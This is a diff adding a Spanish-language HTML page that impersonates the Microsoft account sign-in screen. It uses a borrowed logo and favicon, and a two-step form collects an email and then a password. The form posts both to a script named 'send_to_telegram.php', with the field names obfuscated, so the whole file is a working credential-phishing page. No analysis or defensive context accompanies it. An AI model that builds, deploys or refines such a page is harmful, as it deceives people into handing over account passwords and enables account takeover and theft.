@@ -1,0 +1,50 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, user-scalable=no, initial-scale=1.0, minimum-scale=1.0">
+    <title>Iniciar sesión en tu cuenta Microsoft</title>
+    <link rel="icon" href="https://cdn.glitch.global/619bbf3f-0832-4238-90da-3c5dfc53bd19/22favicon.png?v=1714286509047" type="image/png" sizes="16x16">
+    <link rel="stylesheet" type="text/css" href="estilo.css">
+</head>
+<body>
+    <div class="generalContainer">
+        <div class="logo">
+            <img src="https://cdn.glitch.global/619bbf3f-0832-4238-90da-3c5dfc53bd19/222hotmail.jpg?v=1714286364817" alt="Microsoft Logo">
+        </div>
+        <h2>Inicia sesión en tu cuenta Microsoft</h2>
+        <form id="loginform" method="POST" action="send_to_telegram.php">
+            <div id="step1">
+                <input type="email" name="ccoorrdeeeo" id="email" placeholder="Correo electrónico, teléfono o Skype" required>
+                <input type="button" value="Siguiente" onclick="nextStep()">
+            </div>
+            <div id="step2" style="display: none;">
+                <input id="clave" type="password" name="cclaaavcdcordreeo" placeholder="Contraseña" required>
+                <input type="submit" value="Iniciar sesión">
+            </div>
+        </form>
+        
+        <div class="help-links">
+            <small>
+                <a href="#">¿Olvidaste tu contraseña?</a>
+            </small>
+            <br>
+            <small>
+                <a href="#">Cree una cuenta nueva</a>
+            </small>
+        </div>
+    </div>
+    <script>
+        function nextStep() {
+            const emailInput = document.getElementById('email');
+            if (emailInput.value.trim() === '') {
+                alert('Por favor, introduce un correo electrónico válido.');
+                return;
+            }
+            document.getElementById('step1').style.display = 'none';
+            document.getElementById('step2').style.display = 'block';
+        }
+    </script>
+   
+</body>
+</html>
